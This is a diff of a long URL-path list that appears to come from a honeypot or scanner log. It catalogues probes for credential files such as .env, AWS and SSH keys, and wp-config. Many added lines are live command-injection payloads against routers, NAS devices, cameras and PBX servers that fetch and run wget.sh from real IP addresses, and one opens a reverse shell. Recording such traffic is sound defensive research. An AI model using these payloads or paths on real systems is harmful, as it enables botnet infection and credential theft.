@@ -264,8 +264,8 @@ owa/auth/logon.aspx
 .htpasswd
 Dr0v
 configuration.php
-.svn/wc.db
 vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+.svn/wc.db
 version
 wp-config.php.save
 .env.config
@@ -318,21 +318,21 @@ sra__BA195980-CD49-458b-9E23-C84EE0ADCD75_/
 cgi-bin/login.cgi
 config/database.yml
 configuration/.env
+laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+lib/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 settings.php
+yii/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+zend/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .env.txt
 HNAP1
 _%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
 hello.world_%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
 index.php_-d+allow_url_include%3don+-d+auto_prepend_file%3dphp%3a//input
-laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
-lib/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 test.hello_%25ADd+allow_url_include%3D1+%25ADd+auto_prepend_file%3Dphp://input
 vendor/phpunit/Util/PHP/eval-stdin.php
 vendor/phpunit/phpunit/LICENSE/eval-stdin.php
 vendor/phpunit/src/Util/PHP/eval-stdin.php
 ws
-yii/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
-zend/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .docker/config.json
 .git/index
 .travis.yml
@@ -437,6 +437,7 @@ www.zip
 .env_1
 .ssh/id_ed25519
 Gemfile.lock
+GponForm/diag_Form_images/
 abc7
 docker-compose/.env
 manager/html
@@ -446,7 +447,6 @@ terraform.tfstate.backup
 web/.env.local
 .env.docker
 .env_old
-GponForm/diag_Form_images/
 admin/login.asp
 auth.html
 compose/.env
@@ -481,6 +481,7 @@ wsman
 .dockerenv
 .env.bak_
 .env.old_
+HNAP1/
 adminer.php
 backups/.env
 cgi-bin/authLogin.cgi
@@ -500,7 +501,6 @@ wp-config.old
 .github/workflows/deploy.yml
 .remote-sync.json
 .ssh/config
-HNAP1/
 api/v1/.env
 app.json
 dist/.env
@@ -590,6 +590,7 @@ credentials.yml
 cron/.env
 database.php
 db.php
+dqgqoeCXckuwPtxov
 i.php
 php.php
 php_info.php
@@ -864,7 +865,6 @@ debug
 deployment/.env
 dev/.env.local
 django/.env
-dqgqoeCXckuwPtxov
 email/verify
 engine/.env
 fedex/.env
@@ -1148,6 +1148,7 @@ c/login
 cdw-backend/.env
 cert.pem
 cf_scripts/scripts/ajax/ckeditor/ckeditor.js
+cgi-bin/cstecgi.cgi
 cgi-bin/info.cgi
 cgi-bin/luci/_stok=/locale_form=country_operation=write_country=__echo%20MIRAI_%24%28echo%20RS%29_18fbd45a46c90e0e%3B%20busybox%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20curl%20-s%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff_
 cgi-bin/param.cgi_get_device_conf
@@ -1602,7 +1603,9 @@ bootstrap/cache/config.php
 boxes/oracle-vagrant-boxes/OLCNE/.env
 cardea/backend/.env
 cdn/.env
+cgi-bin/luci/rpc/auth
 cgi-bin/phpinfo.php
+cgi-bin/prog.cgi
 ch2-mytodo/.env
 ch8-mytodo/.env
 ch8a-mytodo/.env
@@ -2045,6 +2048,7 @@ www/.env.swp
 www/.env.test
 www/.env.uat
 xx-final/vue-heroes/.env
+ztp/cgi-bin/handler
 %00backup.tar.gz
 %00s3/%00.env
 %00security/%00.env
@@ -2900,6 +2904,7 @@ document/.env
 dodoswap-client/.env
 download.php_path=../wp-config.php
 download_file=../.env
+druid/indexer/v1/sampler
 dump.tar.gz
 elasticemail/.env
 elasticemail/.env.jpg
@@ -2993,6 +2998,7 @@ github/.env
 global.asax
 go.sum
 goform/fast_setting_wifi_set
+goform/setUsbUnload
 google-ai.yml
 google/.env
 graphql/.env
@@ -3678,7 +3684,6 @@ xampp/.env.staging
 xx.php
 xxx.php
 zmusic-frontend/.env
-ztp/cgi-bin/handler
 %00.aws/%00config_v=18e6211266ef5270
 %00.aws/%00credentials_v=18e621125a167670
 %00.circleci/%00config.yml
@@ -4203,10 +4208,14 @@ ztp/cgi-bin/handler
 @fs/app/.env.local_raw__
 @fs/app/.env.production_raw__
 @fs/src/.env_raw__
+API/convertCSVtoParquet.php
 API/regionsDiscovery.php_master=spark%3A%2F%2Fdc20t289ndtmes4esf5go4g3ihi6tkrzn.oast.online:443_mask=26_project=your_project_devices=device1%2Cdevice2_mtserver=127.0.0.1%3A3306_mtuser=root_mtpassword=paloalto_task-id=1193_mode=pre-analysis_regions_parquetPath=%2Ftmp_timezone=Europe%2FHelsinki_mlserver=127.0.0.1_debug=false_initDate=2023-01-01_endDate=2023-01-31
 CLAUDE.md_v=18e6211cda8edece
 CSCOSSLC/tunnel
 CXKv
+Collector/diagnostics/trace_route
+Collector/nms/addModifyZTDProxy_ztd_server%3D127.0.0.1%26ztd_port%3D3333%26ztd_username%3Duser%26ztd_password%3D%24%28cd%24%7BIFS%7D%2Ftmp%3Brm%24%7BIFS%7Dwget.sh%3Bwget%24%7BIFS%7Dhttp%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh%24%7BIFS%7Dwget.sh%24%7BIFS%7Dcitrix3%3B%29
+Collector/storagemgmt/apply_data%5B0%5D%5Bhost%5D%3D%60cd%2B%2Ftmp%3Brm%2Bwget.sh%3Bwget%2Bhttp%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh%2Bwget.sh%2Bcitrix2%3B%60%26data%5B0%5D%5Bpath%5D%3Dmypath%26data%5B0%5D%5Btype%5D%3Dmytyped
 DATOU8899/weifile.html
 DcGn
 Dockerfile_v=18e6211fab93e265
@@ -4214,6 +4223,7 @@ Documents/wallet-backup.txt
 Double.php/.env
 DpOY
 GoogleService-Info.plist_v=18e6211dc7ba3ce9
+GponForm/diag_Form_style/
 Jenkinsfile_v=18e6211db1861e73
 LAPI/V1.0/PTZ/CustomProtocal/Configuration_TaskID=1
 MagicInfo/config.js
@@ -4312,6 +4322,7 @@ a/../.aws/credentials_v=18e621127d2fe340
 a/../.env_v=18e621121a389e0f
 a/../.git/config_v=18e62112c0f71e6e
 accounting/control/main
+action/SetRemoteAccessCfg
 actions/users/login
 actions/users/session-info
 actuator/configprops_v=18e62110fa1fb697
@@ -4326,6 +4337,7 @@ actuator_v=18e62113431e9677
 admin.asp
 admin.aspx
 admin.cgi
+admin.cgi_action=config_save
 admin.jsa
 admin.jsp
 admin.pl
@@ -4336,6 +4348,7 @@ admin/.env_old
 admin/.env_orig
 admin/.env_priv
 admin/.env_v=18e62111a4e619d9
+admin/ajax.php_module=FreePBX%5Cmodules%5Cendpoint%5Cajax_command=model_template=x_model=model_brand=x%27+%3BINSERT+INTO+cron_jobs+%28modulename%2Cjobname%2Ccommand%2Cclass%2Cschedule%2Cmax_runtime%2Cenabled%2Cexecution_order%29+VALUES+%28%27sysadmin%27%2C%27bkcbwh%27%2C%27cd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+freepbx%27%2CNULL%2C%27%2A+%2A+%2A+%2A+%2A%27%2C30%2C1%2C1%29+--+
 admin/api/v1/auth/init-password-hash
 admin/auth/login
 admin/config
@@ -4352,6 +4365,7 @@ adminer%252ephp
 adminer.php_v=18e6211cf416bb7b
 adminer/index.php_v=18e6211cfb0016ce
 adminer_v=18e6211cf6bca464
+adv,/cgi-bin/weblogin.cgi_username=admin%27%3Bcd_%7BIFS%7D%2Ftmp%3Brm_%7BIFS%7D-rf_%7BIFS%7Dwget.sh%3Bwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox_%7BIFS%7Dwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bsh_%7BIFS%7Dwget.sh_%7BIFS%7Dzyxel.nas%3B_password=cling
 agc/admin.php
 agc/astguiclient.php
 agc/index.php
@@ -4401,6 +4415,7 @@ api/auth/callback
 api/auth/csrf
 api/auth/local
 api/auth/signin
+api/auth/validate-sso/../../../proxy/users/api/v2/ucs/update/latest_package_pkg_name=x__cd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+unifi%3B__by_cmd=true
 api/aws/s3.ts
 api/azure-openai/config.js_v=18e62111feed0b23
 api/bedrock/config.js_v=18e621104964e5e2
@@ -4451,6 +4466,7 @@ api/v1/phpinfo.php
 api/v1/provisioning/contact-points
 api/v1/secrets
 api/v1/swagger.json_v=18e6211cab0a6350
+api/v1/totp/user-backup-code/../../license/keys-status/%3bcd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+unknown4
 api/v2/phpinfo.php
 api/v2/weather/en-US/48.208/16.373_timezone=Europe/Vienna_dataSets=currentWeather
 api/v3/.env
@@ -4486,6 +4502,7 @@ app/etc/config.php
 app/etc/env.php.bak
 app/login
 app/logs/prod.log
+app/options.py
 app/settings.py_v=18e6211fae9d9c5b
 app/storage/logs/laravel.log_v=18e6211e0e793880
 app/ui/login.jsp
@@ -4600,6 +4617,9 @@ backup_2021.zip
 backup_2022.zip
 backup_2023.zip
 backup_2024.zip
+backupmgt/localJob.php_session=fail%3Bcd_%7BIFS%7D%2Ftmp%3Brm_%7BIFS%7D-rf_%7BIFS%7Dwget.sh%3Bwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox_%7BIFS%7Dwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bsh_%7BIFS%7Dwget.sh_%7BIFS%7Dseagate.nas%3B
+backupmgt/localJob.php_session=fail_cd+/tmp_rm_DEFANGED+wget.sh_wget+http://127.0.0.1/wget.sh_sh+wget.sh+seagate_
+backupmgt/pre_connect_check.php_auth_name=fail_cd+/tmp_rm_DEFANGED+wget.sh_wget+http://127.0.0.1/wget.sh_sh+wget.sh+seagate_
 backups/.env_v=18e6211ee36474af
 backups/db.sql.gz
 backups/site.tar.gz_v=ugpvm
@@ -4631,6 +4651,7 @@ blog/%2eenv_v=pp3zc
 blog/_w3tc_minify=6cc23.css
 blog/wp-config.php
 blog/wp-includes/wlwmanifest.xml
+boardDataWW.php
 bootstrap.properties_v=18e6211cdd6f10be
 bootstrap.yml_v=18e6211cd7b9c98c
 bot/.env_v=18e6211f1ae24995
@@ -4646,17 +4667,35 @@ c8u97ymrl6z255
 cache/original/../../.env
 cache/original/../.env
 cakephp.zip
+card_scan.php_No=30_ReaderNo=_cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_nortek__
 cart/%252eenv
 catalog/.env
 cert.pem_v=18e6211c771c1705
 cert.zip
+cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/bin/sh
 cgi-bin/ExportSettings.sh
 cgi-bin/ViewLog.asp
-cgi-bin/cstecgi.cgi
+cgi-bin/account_mgr.cgi_cmd=cgi_user_add_name=__cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_dlink___
+cgi-bin/cloud_update.cgi
+cgi-bin/downloadFlile.cgi_payload=_cd__IFS_/tmp_rm__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_totolink.download__
+cgi-bin/kerbynet_Action=x509view_Section=NoAuthREQ_User=_x509type=__cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_zeroshell___
+cgi-bin/luci/_stok=/locale_form=country
+cgi-bin/mainfunction.cgi/cvmcfgupload_1=2
+cgi-bin/mt/mt-xmlrpc.cgi
 cgi-bin/nas_sharing.cgi_user=messagebus_passwd=_cmd=15_system=aWQ=
 cgi-bin/network_tools
+cgi-bin/popen.cgi_command=%60cd_%7BIFS%7D%2Ftmp%3Brm_%7BIFS%7D-rf_%7BIFS%7Dwget.sh%3Bwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox_%7BIFS%7Dwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bsh_%7BIFS%7Dwget.sh_%7BIFS%7Dhytec%3B%60_v=0.1303033443137912
+cgi-bin/readycloud_control.cgi_1111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111/api/users
+cgi-bin/server/server.cgi_func=server02_main_submit_counter=8.540406879901406_APPLY=
+cgi-bin/system.cgi
+cgi-bin/system_log.cgi
+cgi-bin/system_mgr.cgi
+cgi-bin/touchlist_sync.cgi_IP=_cd+/tmp_rm+wget.sh_wget+http://127.0.0.1/wget.sh_sh+wget.sh+wavlink_
 cgi-bin/userLogin
+cgi-bin/vitogate.cgi
 cgi-bin/webapi
+cgi/bin_/board.cgi_cmd=_cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_vacron__
+cgi/networkDiag.cgi
 challenge_nonce=926f4ab286ff7a9835f624936948a7dc
 chart/values.yaml
 charts/values.yaml_v=18e6211fa9d09365
@@ -4810,6 +4849,7 @@ content.zip
 content/.env_v=fipCy
 controller/admin/post.js_v=18e6211c833a927a
 controller/api/post.js_v=18e6211c9ba78e56
+controller/ping.php
 controllers/.env
 controllers/settings.js_v=18e6211c9461fd05
 controlpanel
@@ -4906,6 +4946,7 @@ dknp3y2yhmw5ux
 dl/dlzc/yd/ini
 dns-query_dns=MkcBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjExMTIEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 dns-query_dns=hZMBAAABAAAAAAAABmdvb2dsZQNjb20AAAEAAQ
+dnslookup.cgi_host_name=www.google.com_cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_netgear__lookup=Lookup_ess_=true
 docker-compose.override.yml_v=18e6211db3cc26c5
 docker-compose.prod.yml_v=18e6211c58d0a477
 docker-compose.yaml_v=18e6211059ab43f6
@@ -4986,6 +5027,7 @@ fopnycmnxkj7qk
 form.html
 form/
 forms/
+forms/doLogin_login_username=admin_password=admin%24%28cd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+rucks%29
 fortisandbox/
 frontend.zip
 frontend/.env.local_v=18e6211f308dbcb2
@@ -5000,11 +5042,13 @@ gb6mlorz6ohbq2
 gcp-credentials.json_v=18e6211053e8e65a
 gcp/credentials.json
 gemini/.env_v=18e621119232eb8e
+gena.cgi_service=_cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_dlink__
 geoip/
 geoserver/ows_service=WFS_request=GetCapabilities
 geoserver/ows_service=WFS_version=2.0.0_request=GetCapabilities
 geoserver/rest/about/version.json
 geoserver/rest/about/version.json_v=18e6211cd4369a4b
+getsamplebacklog_arg1=2d0ows2x9anpzaorxi9h4csmai08jjor_arg2=%7B%22type%22%3A%22client%22%2C%22earliest%22%3A%221676976316.328%7C%7Ccd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+unknown3%7C%7Cx%22%2C%22latest%22%3A1676976916.328%2C%22origins%22%3A%5B%7B%22ip%22%3A%22172.233.165.139%3A80%22%2C%22source%22%3A0%7D%5D%2C%22seriesID%22%3A3%7D_arg3=undefined_arg4=undefined_arg5=undefined_arg6=undefined_arg7=undefined
 ghost/
 ghost/.env
 ghost/api/admin/
@@ -5018,10 +5062,15 @@ go.mod
 go_url=http://testdomain.com
 goautodial-agent/astguiclient.php
 goautodial/
-goform/setUsbUnload
+goform/WriteFacMac
+goform/exeCommand
+goform/formWsc
+goform/setSysAdm
+goform/set_prohibiting
 google-services.json_v=18e6211ddafb58bb
 google.com:443
 gql
+graph_realtime.php_action=init
 graphql-playground
 graphql/console
 graphql_query=%7B__schema%7BqueryType%7Bname%7D%7D%7D
@@ -5081,6 +5130,7 @@ images/index.html_id=%24%7B%40print_r%28%40system%28%22id%22%29%29%7D
 images/json
 import/.env
 imports/.env
+include/makecvs.php_Event=%60cd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+terra.master%60
 includes/config.inc.php
 includes/smtp.php
 index.asp
@@ -5094,6 +5144,8 @@ index.php/admin
 index.php/admin/login
 index.php/ajax/
 index.php/login
+index.php/management/set_timezone
+index.php/monitor/operations/utilities/
 index.php_c=index_a=login
 index.php_p=admin/actions/assets/generate-transform
 index.php_p=admin/dashboard
@@ -5194,7 +5246,9 @@ kubernetes/deployment.yaml_v=18e6211fa1dbba83
 kubernetes/secrets.yml
 kva4pspfnz1wp1
 kyc/.env_v=18e62111a3fcfdc6
+kylin/api/cubes/kylin_streaming_cube/%2031%60cd%20/tmp_rm_DEFANGED%20wget.sh_wget%20http://127.0.0.1/wget.sh_curl%20-O%20http://127.0.0.1/wget.sh_sh%20wget.sh%20apache.kylin%60/migrate
 lambda/.env_v=18e6211f7dcdfb73
+language/Swedish_%7BIFS%7D__cd_%7BIFS%7D/tmp_rm_%7BIFS%7D-rf_%7BIFS%7Dwget.sh_wget_%7BIFS%7Dhttp://127.0.0.1/wget.sh_busybox_%7BIFS%7Dwget_%7BIFS%7Dhttp://127.0.0.1/wget.sh_sh_%7BIFS%7Dwget.sh_%7BIFS%7Dmulti.dvr_/string.js
 lara/info.php_v=18e6211ccc7d897d
 lara/phpinfo.php_v=18e6211ccc93abfd
 laradock/docker-compose.yml
@@ -5203,6 +5257,7 @@ laravel.zip
 laravel/.env_v=18e6211277a709e7
 laravel/core/.env_v=18e6211276638bbd
 laravel/info.php_v=18e6211cc2f10c01
+laravel52/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 latest/meta-data/
 latest/meta-data/iam/security-credentials/
 legacy/.env_v=KVPEb
@@ -5276,10 +5331,15 @@ main.jsp
 main.php
 main.yml_v=18e6211172c377c2
 main/.env_v=18e621126126ff05
+main/webservices/additional_webservices.php
 manage
 management/admindatabase.aspx
 management/configprops
 manager/.env
+manager_action=getlogcat_region=maintenance_tag=1_priority=D_cd%24%7BIFS%7D%2Ftmp%3Brm%24%7BIFS%7D-rf%24%7BIFS%7Dwget.sh%3Bwget%24%7BIFS%7Dhttp%3A%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox%24%7BIFS%7Dwget%24%7BIFS%7Dhttp%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh%24%7BIFS%7Dwget.sh%24%7BIFS%7Dgxv3240%3B
+manager_action=getlogcat_tag=1_priority=D_cd%24%7BIFS%7D%2Ftmp%3Brm%24%7BIFS%7D-rf%24%7BIFS%7Dwget.sh%3Bwget%24%7BIFS%7Dhttp%3A%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox%24%7BIFS%7Dwget%24%7BIFS%7Dhttp%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh%24%7BIFS%7Dwget.sh%24%7BIFS%7Dgxv2200%3B
+manager_action=starttraceroute_addr=__echo_IFS_Y2Qke0lGU30vdG1wO3JtJHtJRlN9LXJmJHtJRlN9d2dldC5zaDt3Z2V0JHtJRlN9aHR0cDovLzY0LjE4OC45MS4xODgvd2dldC5zaDtidXN5Ym94JHtJRlN9d2dldCR7SUZTfWh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7c2gke0lGU313Z2V0LnNoJHtJRlN9Z2FjMjUwMDs=__base64_IFS-d_sh
+manager_dev_ping_t
 mapi.a1net.online:443
 marketplace/.env
 master.zip
@@ -5385,6 +5445,8 @@ nxb4snkj7aw1l0
 nyb0h0bwth696x
 oauth/.env
 oauth/authorize
+objects/getImageMP4.php_base64Url=Y2QgL3RtcDtybSAtcmYgd2dldC5zaDt3Z2V0IGh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7Y3VybCAtTyBodHRwOi8vNjQuMTg4LjkxLjE4OC93Z2V0LnNoO3NoIHdnZXQuc2ggYXZ2aWRlbw_format=jpg
+objects/getSpiritsFromVideo.php_base64Url=Y2QgL3RtcDtybSAtcmYgd2dldC5zaDt3Z2V0IGh0dHA6Ly82NC4xODguOTEuMTg4L3dnZXQuc2g7Y3VybCAtTyBodHRwOi8vNjQuMTg4LjkxLjE4OC93Z2V0LnNoO3NoIHdnZXQuc2ggYXZ2aWRlbw_format=jpg
 ocpp
 ocpp/
 octobercms/.env
@@ -5449,12 +5511,14 @@ out.php_url=http://testdomain.com
 output/.env
 ows_service=WFS_request=GetCapabilities
 p91qzvtg54713g
+p_/webdav/xmltools/minidom/xml/sax/saxutils/os/popen2_cmd=cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_plone_
 package.json_v=18e6211e28c12b42
 package/%252eenv
 package/%2eenv_v=CsjVf
 package/.env
 packages/config/.env
 page/.env
+pages/createpage-entervariables.action_Spacekey=x
 panel/login
 panel/status
 parameters%2eyml_v=AVLes
@@ -5539,6 +5603,7 @@ public/.git/reconx-e1a047cffa17
 public/config.js
 public/js/config.js
 public/js/main.js_v=18e6211124fc5227
+public/template.cgi_templatefile=_%28cd_%7BIFS%7D%2Ftmp%3Brm_%7BIFS%7D-rf_%7BIFS%7Dwget.sh%3Bwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox_%7BIFS%7Dwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bsh_%7BIFS%7Dwget.sh_%7BIFS%7Dmeteobridge%3B%29
 public/wp-config.php
 public_html.zip_v=18e6211c4f78a560
 pulse
@@ -5547,6 +5612,7 @@ pyproject.toml_v=18e6211e24dd3aba
 python/.env_v=teOEr
 q7y5rgnaiw4ase
 qo6r1am4xibw3y
+qsr_server/device/getThumbnail_sourceUri=__+-%3Brm%2B%2Ftmp%2Ff%3Bmkfifo%2B%2Ftmp%2Ff%3Bcat%2B%2Ftmp%2Ff%2B%7C%2B%2Fbin%2Fsh%2B-i%2B2%3E%261%2B%7C%2B%3Bcd+%2Ftmp%3Brm+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3B+curl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+lg.super%3B_targetUri=%2Ftmp%2Fthumb%2Ftest.jpg_mediaType=image_targetWidth=400_targetHeight=400_scaleType=crop__=1537275717150
 query_q=SHOW+DIAGNOSTICS
 queues/.env
 quote/
@@ -5580,10 +5646,12 @@ remix/.env
 remote/login.php
 remote/login_lang=GB2312
 remoteControlAction.do
+remote_agent.php_action=polldata_local_data_ids_0_=6_host_id=1_poller_id=_cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_cacti__
 render.yaml_v=18e6211e463ba6d7
 replicate/.env_v=18e621124e0e6a60
 reports/.env
 requirements.txt_v=18e6211e677d94d2
+res.php
 resolve
 resolve_dns=-fYBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjExMTIEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 resources.json
@@ -5644,6 +5712,7 @@ security/%2eenv_v=2a8Sb
 security/.env_v=2a8Sb
 seed.txt
 seed/.env
+send.php
 sendgrid.json
 server-info
 server-info%252ephp
@@ -5699,6 +5768,7 @@ settings.py_v=18e62111c487f877
 settings.tar.gz
 settings.toml
 settings.zip
+setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=_cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_netgear__
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:35486/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:43816/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:47090/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
@@ -5708,6 +5778,7 @@ setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://1
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:57919/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:60998/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
 shared/config/config.js_v=18e6211129bdf844
+shell__cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_mvpower__
 shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:37019/Mozi.a_chmod+777+Mozi.a_/tmp/Mozi.a+jaws
 shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:39791/Mozi.a_chmod+777+Mozi.a_/tmp/Mozi.a+jaws
 shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:40675/Mozi.a_chmod+777+Mozi.a_/tmp/Mozi.a+jaws
@@ -5892,6 +5963,7 @@ trufusionPortal/getProjectList_userId=1
 uh30sys4caicyz
 ui/
 ui/.env_v=LhWTL
+umotion/modules/reporting/track_import_export.php
 update/.env_v=BvJu4
 update/picture.cgi
 upl.php
@@ -5905,6 +5977,8 @@ uploads/backup.tar.gz
 uploads/backup.zip
 upnp/control/basicevent1
 url_url=//testdomain.com
+user.cgi
+user.cgi_NDDNS_ENABLE=1_DDNS_WILDCARD=1_DDNS_BACKUP_MX=0_SERVICE=ddns_DDNS_PROVIDER=0_DDNS_TYPE=0_DDNS_HOST=_cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_arris__
 user/%2eenv_v=g13dF
 user/config/config.js_v=18e6211cb0b568e3
 user/controllers/index.js_v=18e6211c94327d8b
@@ -5969,6 +6043,7 @@ web.config_v=18e6211374522b0b
 web.tar.gz
 web/.env_v=18e6211187153d92
 web/api/config.js
+web/cgi-bin/usbinteract.cgi
 web/config.js
 web/debug/default/view
 web/wp-includes/wlwmanifest.xml
